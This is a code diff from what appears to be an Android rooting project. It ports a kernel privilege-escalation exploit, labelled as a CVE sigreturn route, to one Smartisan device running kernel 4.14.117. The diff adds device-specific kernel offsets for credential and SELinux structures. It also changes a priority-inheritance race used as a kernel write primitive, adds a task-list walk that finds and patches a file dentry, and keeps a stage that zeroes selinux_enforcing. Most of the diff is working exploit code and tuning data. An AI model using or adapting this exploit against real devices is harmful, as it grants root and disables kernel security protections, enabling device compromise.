@@ -1,0 +1,461 @@
+diff --git a/app/build.gradle.kts b/app/build.gradle.kts
+index 0911d34..23d4fdc 100644
+--- a/app/build.gradle.kts
++++ b/app/build.gradle.kts
+@@ -65,7 +65,7 @@ android {
+     }
+     defaultConfig {
+         applicationId = "org.lsposed.lsprivilege"
+-        minSdk = 30
++        minSdk = 29
+         targetSdk = 37
+         versionCode = gitVersionCode
+         versionName = appVersionName
+@@ -174,8 +174,10 @@ tasks.matching { task ->
+     (task.name.startsWith("merge") && task.name.endsWith("JniLibFolders")) ||
+         (task.name.startsWith("merge") && task.name.endsWith("NativeLibs"))
+ }.configureEach {
+-    dependsOn(rootProject.tasks.named("prepareLSPrivilegeJniLibs"))
+-    dependsOn(rootProject.tasks.named("prepareLSPrivilegeExtractJniLibs"))
++    if (providers.gradleProperty("lspriv.prebuiltJni").orNull != "true") {
++        dependsOn(rootProject.tasks.named("prepareLSPrivilegeJniLibs"))
++        dependsOn(rootProject.tasks.named("prepareLSPrivilegeExtractJniLibs"))
++    }
+ }
+ 
+ dependencies {
+diff --git a/app/src/main/assets/kernel_profiles/4.14.117-perf+.conf b/app/src/main/assets/kernel_profiles/4.14.117-perf+.conf
+new file mode 100644
+index 0000000..5921c7e
+--- /dev/null
++++ b/app/src/main/assets/kernel_profiles/4.14.117-perf+.conf
+@@ -0,0 +1,89 @@
++# LSPrivilege kernel profile - SMARTISAN DT1901A (delta/aries), Smartisan OS 8.0.4
++# VALIDATED on device (2026-12-18) with the delta-ported sigreturn route:
++# derived offline from the verified 8.0.4 boot.img, then exercised end-to-end
++# on DT1901A (kernel 4.14.117-perf+). See profiles/dt1901a/profile-derivation.md
++# and docs/verification.md in the DT1901A_4.14_Jailbreak repository.
++release = "4.14.117-perf+"
++schema_version = 1
++kernel_major = 4
++recommend_shizuku = 1
++backend = "cve_2026_43499_sigreturn"
++kernel_phys_load = 2282225664      # 0x88080000 (0x80000000 + 0x8080000; LIKELY)
++kernel_phys_offset = 2147483648    # 0x80000000 DRAM base
++image_text_base = -549621071872    # 0xffffff8008080000
++
++execution {
++  recommended_cpus { main = 4 consumer = 5 }   # both gold cluster (2.42 GHz)
++}
++
++route {
++  sigreturn_stack {
++    waiter_off = 216
++    probe_low = 41592
++    probe_high = 43344
++    holder_get_fd_set_off = 2087056
++    holder_core_select_off = 2086536
++    holder_do_select_off = 2087296
++    ashmem_misc_fops = 30474584
++    ashmem_fops = 19449336
++    cred_uid_off = 4
++    cred_securebits_off = 36
++    cred_caps_off = 40
++    caps_slots = 3
++    futex_wake_off = 935040
++    futex_wake_size = 672
++    kaslr_align = 2097152
++    configfs_read_off = 2604496
++    configfs_write_off = 2605544
++    ashmem_ioctl_off = 12845472
++    ashmem_compat_ioctl_off = 12847520
++    ashmem_mmap_off = 12847600
++    ashmem_open_off = 12847896
++    ashmem_release_off = 12848016
++    noop_llseek_off = 1978456
++  }
++}
++fallback { to = "none" }
++
++kernelsnitch {
++  collisions = 6                   # tuning from 4.14 reference; advisory
++  mm_struct_sz = 880               # 0x370; fork_init kmem_cache_create("mm_struct")
++}
++task_struct {
++  prio = 160
++  normal_prio = 168
++  sched_task_group = 896
++  pi_lock = 2148
++  pi_waiters = 2160
++  pi_top_task = 2176
++  pi_blocked_on = 2184
++  pid = 1528
++  tgid = 1532
++  atomic_flags = 1472
++  real_cred = 1952
++  cred = 1960
++  comm = 1968
++  tasks = 1272
++  seccomp = 2120
++}
++cred {
++  copy_size = 168                  # 0xa8; cred_init kmem_cache_create size
++  usage_offset = 0                 # init_cred[0] == 4
++  usage_value = 1
++  caps_offset = 40                 # cap_inheritable (0x28)
++  caps_count = 5
++  caps_value = -1
++  ref_count = 0
++}
++offset {
++  init_task = 28951488
++  init_cred = 29018176
++  empty_zero_page = 31092736
++  root_task_group = 31120384
++  selinux_enforcing = 37814272
++  selinux_blob_sizes = 0
++  security_hook_heads = 0
++  slide_nfulnl_logger = 28909800
++  slide_loggers_0_1 = 28909576
++  slide_boot_id = 31762488
++}
+diff --git a/app/src/main/assets/kernel_profiles/index.conf b/app/src/main/assets/kernel_profiles/index.conf
+index 117f512..58d8c1d 100644
+--- a/app/src/main/assets/kernel_profiles/index.conf
++++ b/app/src/main/assets/kernel_profiles/index.conf
+@@ -6,6 +6,7 @@ profiles = [
+   { release = "6.1-template", file = "6.1-template.conf" }
+   { release = "6.6-template", file = "6.6-template.conf" }
+   { release = "6.12-template", file = "6.12-template.conf" }
++  { release = "4.14.117-perf+", file = "4.14.117-perf+.conf" }
+   { release = "4.14.190-perf+", file = "4.14.190-perf+.conf" }
+   { release = "5.10.236-android12-9-00014-gb97c62c4e7d1-ab13436420", file = "5.10.236-android12-9-00014-gb97c62c4e7d1-ab13436420.conf" }
+   { release = "5.15.41-android13-8-g8dc4c75ab7d8-ab1673212412", file = "5.15.41-android13-8-g8dc4c75ab7d8-ab1673212412.conf" }
+diff --git a/app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt b/app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt
+index f73922d..5667d43 100644
+--- a/app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt
++++ b/app/src/main/kotlin/org/lsposed/lsprivilege/ui/MainActivity.kt
+@@ -6,7 +6,6 @@ import android.content.Intent
+ import android.net.Uri
+ import android.os.Bundle
+ import android.provider.DocumentsContract
+-import android.view.WindowInsetsController
+ import android.view.WindowManager
+ import android.widget.Toast
+ import androidx.activity.ComponentActivity
+@@ -17,6 +16,7 @@ import androidx.compose.runtime.Composable
+ import androidx.compose.runtime.LaunchedEffect
+ import androidx.compose.runtime.getValue
+ import androidx.core.net.toUri
++import androidx.core.view.WindowCompat
+ import androidx.lifecycle.compose.collectAsStateWithLifecycle
+ import androidx.lifecycle.viewmodel.initializer
+ import androidx.lifecycle.viewmodel.viewModelFactory
+@@ -134,22 +134,13 @@ class MainActivity : ComponentActivity() {
+     }
+ 
+     private fun setupSystemBars() {
+-        val controller = window.decorView.windowInsetsController ?: return
+-        val lightStatus = if (resources.getBoolean(R.bool.window_light_status_bar)) {
+-            WindowInsetsController.APPEARANCE_LIGHT_STATUS_BARS
+-        } else {
+-            0
+-        }
+-        val lightNavigation = if (resources.getBoolean(R.bool.window_light_navigation_bar)) {
+-            WindowInsetsController.APPEARANCE_LIGHT_NAVIGATION_BARS
+-        } else {
+-            0
+-        }
+-        controller.setSystemBarsAppearance(
+-            lightStatus or lightNavigation,
+-            WindowInsetsController.APPEARANCE_LIGHT_STATUS_BARS or
+-                    WindowInsetsController.APPEARANCE_LIGHT_NAVIGATION_BARS,
+-        )
++        /* WindowInsetsControllerCompat falls back to systemUiVisibility below
++         * API 30, so the same code path runs on Android 10 (DT1901A). */
++        val controller = WindowCompat.getInsetsController(window, window.decorView)
++        controller.isAppearanceLightStatusBars =
++            resources.getBoolean(R.bool.window_light_status_bar)
++        controller.isAppearanceLightNavigationBars =
++            resources.getBoolean(R.bool.window_light_navigation_bar)
+     }
+ 
+     private companion object {
+diff --git a/src/core/race/threads.cpp b/src/core/race/threads.cpp
+index a4db50c..61857d4 100644
+--- a/src/core/race/threads.cpp
++++ b/src/core/race/threads.cpp
+@@ -131,7 +131,11 @@ namespace lsprivilege::race {
+                     int32_t consumer_nice = session::g_exploit_session.profile.has_compact_waiter()
+                                             ? (calls_this_seq % 19) + 1
+                                             : kernel::PSELECT_CONSUMER_NICE;
+-                    long sched_ret = support::sched_setattr_tid(tid, consumer_nice);
++                    /* Alternate SCHED_BATCH (3) / SCHED_NORMAL (0) per arm so a
++                     * second sigreturn write in the same process changes policy
++                     * and reaches rt_mutex_adjust_pi again. */
++                    int32_t consumer_policy = (seq & 1) ? 3 : 0;
++                    long sched_ret = support::sched_setattr_tid(tid, consumer_policy, consumer_nice);
+                     if (sched_ret != 0) {
+                         struct timespec ft = {.tv_sec = 0, .tv_nsec = 50000000};
+                         long fret = support::futex_op(
+diff --git a/src/core/route/sigreturn/sigreturn_holder.cpp b/src/core/route/sigreturn/sigreturn_holder.cpp
+index 52da829..a25132c 100644
+--- a/src/core/route/sigreturn/sigreturn_holder.cpp
++++ b/src/core/route/sigreturn/sigreturn_holder.cpp
+@@ -221,12 +221,17 @@ namespace lsprivilege::route::sigreturn_stack {
+                     const uintptr_t gf = text_addr(state().layout.holder_get_fd_set_off.value_or(0));
+                     const uintptr_t cs = text_addr(state().layout.holder_core_select_off.value_or(0));
+                     const uintptr_t ds = text_addr(state().layout.holder_do_select_off.value_or(0));
+-                    if (sample.ip >= gf && sample.ip < gf + 0xe0) {
++                    /* DT1901A (delta) 4.14.117 build shapes: get_fd_set is
++                     * 0xc8 bytes; do_select is 0x678 bytes and keeps &fds no
++                     * longer in x19 after +0x2e0, while its frame is 0x3a0 and
++                     * core_sys_select's stack_fds sits at parent sp+0x50, so
++                     * the holder table is do_select sp + 0x3f0 throughout. */
++                    if (sample.ip >= gf && sample.ip < gf + 0xc8) {
+                         c = x19;
+                     } else if (sample.ip >= cs + 0x20 && sample.ip < cs + 0x208) {
+                         c = sp + 0x50;
+-                    } else if (sample.ip >= ds + 0x30 && sample.ip < ds + 0x6f8) {
+-                        c = x19 + 0x30;
++                    } else if (sample.ip >= ds + 0x30 && sample.ip < ds + 0x678) {
++                        c = sp + 0x3f0;
+                     }
+                     if (c && (c & 7) == 0 && is_kernel_ptr(c)) cand[nc++] = c;
+                 }
+@@ -363,7 +368,9 @@ namespace lsprivilege::route::sigreturn_stack {
+             while (sample_next(&sampler, &p, end, &sample, &regs_n)) {
+                 samples++;
+                 if (regs_n >= 32 && sample.ip >= low && sample.ip < high) {
+-                    base = sample.regs[31] + 0x40;
++                    /* DT1901A sys_rt_sigreturn copies fpsimd vregs to sp+0x10
++                     * (frame 0x280), not the OnePlus 4.14.190 sp+0x40. */
++                    base = sample.regs[31] + 0x10;
+                     break;
+                 }
+             }
+diff --git a/src/core/route/sigreturn_stack_route.cpp b/src/core/route/sigreturn_stack_route.cpp
+index 59de17c..d190e45 100644
+--- a/src/core/route/sigreturn_stack_route.cpp
++++ b/src/core/route/sigreturn_stack_route.cpp
+@@ -220,6 +220,25 @@ namespace lsprivilege::route::sigreturn_stack {
+         constexpr uint32_t kFakeWaiterPrio = 130;
+         constexpr uint64_t kSpinMax = 2000000000ULL;
+ 
++        /* DT1901A 4.14.117 struct offsets for the configfs write_bin_file
++         * dentry workaround (disassembly-verified on the 8.0.4 kernel):
++         *   task_struct.files   = 0x7d0  (exit_files: ldr x19,[x0,#0x7d0])
++         *   files_struct.fdt    = 0x20   (__close_fd: ldr x8,[x19,#0x20])
++         *   fdtable.fd          = 0x8    (__close_fd: ldr x9,[x8,#0x8])
++         *   struct file.f_path.dentry = 0x18 (configfs_write_bin_file)
++         *   dentry.d_fsdata     = 0x78   (configfs_write_bin_file)
++         * 4.14.117's configfs_write_bin_file calls to_bin_attr(dentry)
++         * before taking the buffer mutex and dereferences dentry->d_fsdata;
++         * the 4.14.190 reference has cfg_max_size in configfs_buffer and does
++         * not. One extra PI write points d_fsdata at the holder stack table
++         * (readable, s_element = word7 = 0), whose cb_max_size dereference is
++         * skipped because ppos+count == bin_buffer_size. */
++        constexpr uintptr_t kDeltaTaskFilesOff = 0x7d0;
++        constexpr uintptr_t kDeltaFilesFdtOff = 0x20;
++        constexpr uintptr_t kDeltaFdtableFdOff = 0x8;
++        constexpr uintptr_t kDeltaFileDentryOff = 0x18;
++        constexpr uintptr_t kDeltaDentryFsdataOff = 0x78;
++
+         void build_overlay(uintptr_t base, uintptr_t value, uintptr_t target) {
+             const int32_t waiter_off = state().layout.waiter_off.value_or(-1);
+             if (waiter_off < 0 || static_cast<size_t>(waiter_off) + 0x50 > kOverlayBytes)
+@@ -359,7 +378,67 @@ namespace lsprivilege::route::sigreturn_stack {
+                    static_cast<ssize_t>(len);
+         }
+ 
+-        bool acquire_channel(uintptr_t misc_fops, uintptr_t real_fops) {
++        bool cfg_read_bytes(int32_t fd, uintptr_t target, void *data, size_t len) {
++            return configfs_read_once(fd, target, data, len) ==
++                   static_cast<ssize_t>(len);
++        }
++
++        bool cfg_read_u64(int32_t fd, uintptr_t target, uint64_t *value) {
++            return cfg_read_bytes(fd, target, value, sizeof(*value));
++        }
++
++        /* Locate our process's open file table through init_task.tasks and
++         * return f_path.dentry of descriptor @fd (used by the 4.14.117
++         * configfs_write_bin_file dentry workaround). */
++        uintptr_t find_fd_dentry(int32_t fd, pid_t tgid) {
++            const profile::kernel_offsets *values =
++                    session::g_exploit_session.profile.values();
++            if (!values) return 0;
++            const uintptr_t tasks_off = values->task.tasks;
++            const uintptr_t pid_off = values->task.pid;
++            const uintptr_t tgid_off = values->task.tgid;
++            const uintptr_t init_tasks =
++                    image_alias(values->offsets.init_task + tasks_off);
++            uint64_t next = 0;
++            if (!cfg_read_u64(fd, init_tasks, &next)) return 0;
++            for (int32_t i = 0; i < 8192 && next && next != init_tasks; i++) {
++                const uintptr_t task = next - tasks_off;
++                uint32_t pid = 0;
++                uint32_t found_tgid = 0;
++                const bool have_ids =
++                        cfg_read_bytes(fd, task + pid_off, &pid, sizeof(pid)) &&
++                        cfg_read_bytes(fd, task + tgid_off, &found_tgid,
++                                       sizeof(found_tgid));
++                if (have_ids &&
++                    (found_tgid == static_cast<uint32_t>(tgid) ||
++                     pid == static_cast<uint32_t>(tgid))) {
++                    uint64_t files = 0, fdt = 0, fdt_fd = 0, file = 0, dentry = 0;
++                    if (!cfg_read_u64(fd, task + kDeltaTaskFilesOff, &files) ||
++                        !is_kernel_ptr(static_cast<uintptr_t>(files)) ||
++                        !cfg_read_u64(fd, static_cast<uintptr_t>(files) +
++                                              kDeltaFilesFdtOff, &fdt) ||
++                        !is_kernel_ptr(static_cast<uintptr_t>(fdt)) ||
++                        !cfg_read_u64(fd, static_cast<uintptr_t>(fdt) +
++                                              kDeltaFdtableFdOff, &fdt_fd) ||
++                        !is_kernel_ptr(static_cast<uintptr_t>(fdt_fd)) ||
++                        !cfg_read_u64(fd, static_cast<uintptr_t>(fdt_fd) +
++                                              static_cast<uintptr_t>(fd) * 8, &file) ||
++                        !is_kernel_ptr(static_cast<uintptr_t>(file)) ||
++                        !cfg_read_u64(fd, static_cast<uintptr_t>(file) +
++                                              kDeltaFileDentryOff, &dentry) ||
++                        !is_kernel_ptr(static_cast<uintptr_t>(dentry))) {
++                        return 0;
++                    }
++                    return static_cast<uintptr_t>(dentry);
++                }
++                if (!cfg_read_u64(fd, next, &next)) return 0;
++            }
++            return 0;
++        }
++
++        bool acquire_channel(race::PiRace *race, uintptr_t base,
++                             uintptr_t misc_fops, uintptr_t real_fops,
++                             int32_t dentry_patch_sequence) {
+             int32_t fd = -1;
+             for (int32_t attempt = 0; attempt < kAcquireCandidates; attempt++) {
+                 if (state().candidate_count >=
+@@ -379,6 +458,30 @@ namespace lsprivilege::route::sigreturn_stack {
+                 break;
+             }
+             if (fd < 0) return false;
++            /* 4.14.117 configfs_write_bin_file resolves to_bin_attr(dentry)
++             * before taking the buffer mutex, and the ashmem misc dentry has
++             * d_fsdata == NULL. Point d_fsdata at the holder stack table with
++             * one more PI write; its s_element word is 0 and the cb_max_size
++             * dereference is skipped because ppos+count == bin_buffer_size. */
++            const uintptr_t dentry = find_fd_dentry(fd, getpid());
++            if (!dentry) {
++                pr_error("sigreturn dentry leak failed fd=%d\n", fd);
++                return false;
++            }
++            if (!arm_and_walk(race, base, state().holder_table.load(),
++                              dentry + kDeltaDentryFsdataOff,
++                              dentry_patch_sequence)) {
++                pr_error("sigreturn dentry patch failed dentry=%016zx\n",
++                         static_cast<size_t>(dentry));
++                return false;
++            }
++            uint64_t patched = 0;
++            if (!read_u64(fd, dentry + kDeltaDentryFsdataOff, &patched) ||
++                patched != state().holder_table.load()) {
++                pr_error("sigreturn dentry patch verify got=%016llx\n",
++                         static_cast<unsigned long long>(patched));
++                return false;
++            }
+             const uint64_t noop = image_alias(state().layout.noop_llseek_off.value_or(0));
+             (void) write_bytes(fd, state().holder_table.load() +
+                                         static_cast<uintptr_t>(kFopsWordLlseek * 8),
+@@ -420,7 +523,8 @@ namespace lsprivilege::route::sigreturn_stack {
+             }
+             if (calls_out) *calls_out = calls;
+             if (successes_out) *successes_out = successes;
+-            const bool acquired = acquire_channel(misc, real);
++            const bool acquired = acquire_channel(
++                race, base, misc, real, kSigreturnAttempts + 2);
+             if (acquired) return true;
+             /* The global fops may still point at the holder table. Restore it
+              * with the same primitive before reporting the missed race. */
+diff --git a/src/core/session/backend/cve_2026_43499_sigreturn_backend.cpp b/src/core/session/backend/cve_2026_43499_sigreturn_backend.cpp
+index b5203df..bb1d186 100644
+--- a/src/core/session/backend/cve_2026_43499_sigreturn_backend.cpp
++++ b/src/core/session/backend/cve_2026_43499_sigreturn_backend.cpp
+@@ -78,7 +78,7 @@ namespace lsprivilege::session::backend {
+                 route::sigreturn_image_address(values->offsets.selinux_enforcing),
+                 memory::WriteMode::Zero, already_permissive ? 1 : session.profile.w1_attempts(),
+                 session.profile.w1_settle_us(), victim::verify_selinux_stage,
+-                nullptr, 0);
++                nullptr, 0); /* leaf=0 -> preserve_child=true -> 1-byte zero (keeps ss_initialized at +4) */
+             if (!ok) {
+                 pr_warning("Write 1 failed\n");
+                 return StageResult::Failed;
+diff --git a/src/core/support/decls.hpp b/src/core/support/decls.hpp
+index 02d70ec..94a3b24 100644
+--- a/src/core/support/decls.hpp
++++ b/src/core/support/decls.hpp
+@@ -26,7 +26,7 @@ namespace lsprivilege::support {
+         uint32_t *uaddr, int32_t op, uint32_t val,
+         const void *timeout_or_value, uint32_t *uaddr2, uint32_t val3);
+ 
+-    long sched_setattr_tid(int32_t tid, int32_t nice_value);
++    long sched_setattr_tid(int32_t tid, int32_t policy_value, int32_t nice_value);
+ 
+     void put64(unsigned char *p, size_t off, uint64_t value);
+ 
+diff --git a/src/core/support/util.cpp b/src/core/support/util.cpp
+index 9aea325..662f51d 100644
+--- a/src/core/support/util.cpp
++++ b/src/core/support/util.cpp
+@@ -159,16 +159,20 @@ namespace lsprivilege::support {
+         return syscall(SYS_futex, uaddr, op, val, timeout_or_value, uaddr2, val3);
+     }
+ 
+-    long sched_setattr_tid(int32_t tid, int32_t nice_value) {
++    long sched_setattr_tid(int32_t tid, int32_t policy_value, int32_t nice_value) {
+         kernel::local_sched_attr attr;
+         memset(&attr, 0, sizeof(attr));
+         attr.size = sizeof(attr);
+-        attr.sched_policy = 3; /* SCHED_BATCH — nice change triggers PI walk (pi=true) */
++        /* Alternating fair policies (SCHED_BATCH/SCHED_NORMAL) keep each PI arm
++         * out of __sched_setscheduler's no-op early return; sched_setattr passes
++         * pi=true, so rt_mutex_adjust_pi() runs once per arm. */
++        attr.sched_policy = static_cast<uint32_t>(policy_value);
+         attr.sched_nice = nice_value;
+         errno = 0;
+         long ret = syscall(274, tid, &attr, 0);
+         if (ret != 0) {
+-            pr_error("sched_setattr(%d,BATCH,nice=%d) ret=%ld errno=%d\n", tid, nice_value, ret, errno);
++            pr_error("sched_setattr(%d,policy=%d,nice=%d) ret=%ld errno=%d\n", tid,
++                     policy_value, nice_value, ret, errno);
+         }
+         return ret;
+     }
+@@ -746,4 +750,4 @@ namespace lsprivilege::support {
+         }
+         return 0;
+     }
+-} // namespace lsprivilege::support
++} // namespace lsprivilege::support
+\ No newline at end of file
+diff --git a/tools/extract_rs/examples/disasm_at.rs b/tools/extract_rs/examples/disasm_at.rs
+new file mode 100644
+index 0000000..3271058
+--- /dev/null
++++ b/tools/extract_rs/examples/disasm_at.rs
+@@ -0,0 +1,18 @@
++use std::env;
++use lsprivilege_extract::disasm;
++
++fn main() {
++    let args: Vec<String> = env::args().collect();
++    if args.len() < 4 {
++        eprintln!("usage: disasm_at <kernel-image> <start-offset-hex> <stop-offset-hex>");
++        std::process::exit(2);
++    }
++    let data = std::fs::read(&args[1]).expect("read kernel");
++    let parse = |s: &str| usize::from_str_radix(s.trim_start_matches("0x"), 16).expect("hex");
++    let start = parse(&args[2]);
++    let stop = parse(&args[3]);
++    let lines = disasm::disassemble_range(&data, start, stop).expect("disassemble");
++    for (i, line) in lines.iter().enumerate() {
++        println!("{:08x}: {}", start + i * 4, line);
++    }
++}
